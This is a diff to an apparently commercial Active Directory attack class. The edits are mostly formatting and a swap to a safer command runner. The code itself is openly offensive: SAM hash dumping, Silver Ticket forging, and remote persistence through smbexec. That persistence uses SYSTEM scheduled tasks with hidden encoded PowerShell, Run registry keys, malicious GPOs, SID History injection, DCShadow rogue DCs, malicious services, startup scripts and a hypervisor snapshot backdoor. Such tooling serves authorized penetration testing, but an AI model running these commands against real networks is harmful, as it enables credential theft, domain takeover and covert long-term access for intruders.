@@ -10,10 +10,9 @@ For authorized security testing only.
 Copyright (c) 2024-2025 BlackSentinel Strike - All Rights Reserved
 """
 import subprocess
+from modules import safe_exec
 import json
 import os
-import re
-import tempfile
 from datetime import datetime
 
 
@@ -29,7 +28,7 @@ class ADAttack:
     def run_command(self, cmd, timeout=30):
         """Execute command and return output"""
         try:
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             output = result.stdout + result.stderr
             if output.strip():
                 return output
@@ -221,7 +220,9 @@ class ADAttack:
                 timeout=30
             )
         else:
-            output = self.run_command(f"samdump2 /tmp/registry/sam /tmp/registry/system 2>/dev/null || echo 'SAM files not available'", timeout=30)
+            output = self.run_command(
+                "samdump2 /tmp/registry/sam /tmp/registry/system 2>/dev/null || echo 'SAM files not available'",
+                timeout=30)
         self.results['sam'] = output
         return output
 
@@ -296,7 +297,9 @@ class ADAttack:
                 timeout=30
             )
         else:
-            output = self.run_command(f"smbclient -L {target} -N -c 'querydominfo' 2>/dev/null || echo 'Could not query'", timeout=15)
+            output = self.run_command(
+                f"smbclient -L {target} -N -c 'querydominfo' 2>/dev/null || echo 'Could not query'",
+                timeout=15)
         self.results['password_policy'] = output
         return output
 
@@ -474,7 +477,7 @@ class ADAttack:
     def credential_silver_ticket(self, target, domain, sid, nt_hash, service, username="Administrator"):
         """Forge Silver Ticket for specific service"""
         self.log(f"[*] Forging Silver Ticket for {service} on {target}")
-        sid_upper = sid.upper()
+        sid.upper()
         output = self.run_command(
             f"ticketer.py -nthash {nt_hash} -domain-sid {sid} -domain {domain} "
             f"-spn {service}/{target} -dc-ip {target} {username}",
@@ -681,23 +684,33 @@ class ADAttack:
         self.results['rdp'] = output
         return output
 
-    def lateral_persistence_scheduled_task(self, target, username, password, task_name="Updater", command="powershell -ep bypass -w hidden -enc <base64>"):
+    def lateral_persistence_scheduled_task(
+            self,
+            target,
+            username,
+            password,
+            task_name="Updater",
+            command="powershell -ep bypass -w hidden -enc <base64>"):
         """Create scheduled task for persistence"""
         self.log(f"[*] Creating scheduled task {task_name} on {target}")
         output = self.run_command(
             f"smbexec.py {username}:{password}@{target} 'schtasks /create /tn {task_name} /tr \"{command}\" /sc onstart /ru SYSTEM /f'",
-            timeout=30
-        )
+            timeout=30)
         self.results['scheduled_task'] = output
         return output
 
-    def lateral_persistence_registry(self, target, username, password, key_name="Updater", command="C:\\Windows\\System32\\calc.exe"):
+    def lateral_persistence_registry(
+            self,
+            target,
+            username,
+            password,
+            key_name="Updater",
+            command="C:\\Windows\\System32\\calc.exe"):
         """Create registry Run key for persistence"""
         self.log(f"[*] Creating registry persistence on {target}")
         output = self.run_command(
             f"smbexec.py {username}:{password}@{target} 'reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v {key_name} /t REG_SZ /d \"{command}\" /f'",
-            timeout=30
-        )
+            timeout=30)
         self.results['reg_persist'] = output
         return output
 
@@ -725,8 +738,7 @@ class ADAttack:
         if domain:
             output = self.run_command(
                 f"smbclient //{target}/C$ -U '{domain}/{username}%{password}' -c 'put {local_file} {remote_path}' 2>/dev/null",
-                timeout=30
-            )
+                timeout=30)
         else:
             output = self.run_command(
                 f"smbclient //{target}/C$ -U '{username}%{password}' -c 'put {local_file} {remote_path}' 2>/dev/null",
@@ -830,7 +842,14 @@ class ADAttack:
         self.results['dsrm'] = output
         return output
 
-    def persistence_custom_gpo(self, target, domain, username, password, gpo_name="SecurityUpdate", command="powershell -ep bypass -w hidden -enc <base64>"):
+    def persistence_custom_gpo(
+            self,
+            target,
+            domain,
+            username,
+            password,
+            gpo_name="SecurityUpdate",
+            command="powershell -ep bypass -w hidden -enc <base64>"):
         """Create malicious GPO for persistence"""
         self.log(f"[*] Creating malicious GPO {gpo_name}")
         output = self.run_command(
@@ -854,7 +873,14 @@ class ADAttack:
         self.results['adminsdholder'] = output
         return output
 
-    def persistence_sid_history(self, target, domain, username, password, target_user="backdoor", fake_sid="S-1-5-21-FAKE-SID"):
+    def persistence_sid_history(
+            self,
+            target,
+            domain,
+            username,
+            password,
+            target_user="backdoor",
+            fake_sid="S-1-5-21-FAKE-SID"):
         """Inject SID History for persistence"""
         self.log(f"[*] Injecting SID History for {target_user}")
         output = self.run_command(
@@ -879,7 +905,7 @@ class ADAttack:
 
     def persistence_dcshadow(self, target, domain, username, password, rogue_dc="ROGUE-DC"):
         """Register rogue DC via DCShadow"""
-        self.log(f"[*] Attempting DCShadow registration")
+        self.log("[*] Attempting DCShadow registration")
         output = self.run_command(
             f"dcshadow.py {domain}/{username}:{password} -dc-ip {target} "
             f"--name {rogue_dc} 2>/dev/null || "
@@ -889,7 +915,13 @@ class ADAttack:
         self.results['dcshadow'] = output
         return output
 
-    def persistence_malicious_service(self, target, username, password, service_name="UpdSvc", command="C:\\Windows\\System32\\cmd.exe"):
+    def persistence_malicious_service(
+            self,
+            target,
+            username,
+            password,
+            service_name="UpdSvc",
+            command="C:\\Windows\\System32\\cmd.exe"):
         """Create malicious Windows service"""
         self.log(f"[*] Creating malicious service {service_name} on {target}")
         output = self.run_command(
@@ -901,7 +933,14 @@ class ADAttack:
         self.results['malicious_service'] = output
         return output
 
-    def persistence_scheduled_task_payload(self, target, username, password, task_name="SystemCheck", trigger_time="09:00", command="powershell -ep bypass -w hidden -enc <base64>"):
+    def persistence_scheduled_task_payload(
+            self,
+            target,
+            username,
+            password,
+            task_name="SystemCheck",
+            trigger_time="09:00",
+            command="powershell -ep bypass -w hidden -enc <base64>"):
         """Create scheduled task with payload"""
         self.log(f"[*] Creating scheduled task {task_name} on {target}")
         output = self.run_command(
@@ -913,7 +952,13 @@ class ADAttack:
         self.results['persist_task'] = output
         return output
 
-    def persistence_startup_script(self, target, username, password, script_name="update.ps1", command="Start-Process C:\\Windows\\System32\\cmd.exe"):
+    def persistence_startup_script(
+            self,
+            target,
+            username,
+            password,
+            script_name="update.ps1",
+            command="Start-Process C:\\Windows\\System32\\cmd.exe"):
         """Create startup script for persistence"""
         self.log(f"[*] Creating startup script on {target}")
         output = self.run_command(
@@ -925,9 +970,15 @@ class ADAttack:
         self.results['startup_script'] = output
         return output
 
-    def persistence_hypervisor_backdoor(self, target, username, password, vm_name="DC-Clone", iso_path="C:\\temp\\payload.iso"):
+    def persistence_hypervisor_backdoor(
+            self,
+            target,
+            username,
+            password,
+            vm_name="DC-Clone",
+            iso_path="C:\\temp\\payload.iso"):
         """Create VM snapshot for hypervisor persistence"""
-        self.log(f"[*] Creating VM snapshot backdoor")
+        self.log("[*] Creating VM snapshot backdoor")
         output = self.run_command(
             f"smbexec.py {username}:{password}@{target} "
             f"'powershell -Command \"Get-VM | Checkpoint-VM -SnapshotName \\\"Before-Maintenance\\\"' 2>/dev/null || "
@@ -1003,8 +1054,7 @@ class ADAttack:
         if username and password:
             output = self.run_command(
                 f"ldapsearch -x -H ldap://{target} -D '{username}' -w '{password}' -b '' -s base namingContexts 2>&1 | head -10",
-                timeout=15
-            )
+                timeout=15)
         else:
             output = self.run_command(
                 f"ldapsearch -x -H ldap://{target} -b '' -s base namingContexts 2>&1 | head -10",
@@ -1080,7 +1130,7 @@ class ADAttack:
     def cleanup_all(self):
         """Cleanup all temporary files"""
         self.log("[*] Cleaning up temporary files")
-        output = self.run_command(
+        _ = self.run_command(
             "rm -f /tmp/*.kirbi /tmp/*.ccache /tmp/*.txt 2>/dev/null || echo 'Cleanup complete'"
         )
         self.clear_captures()
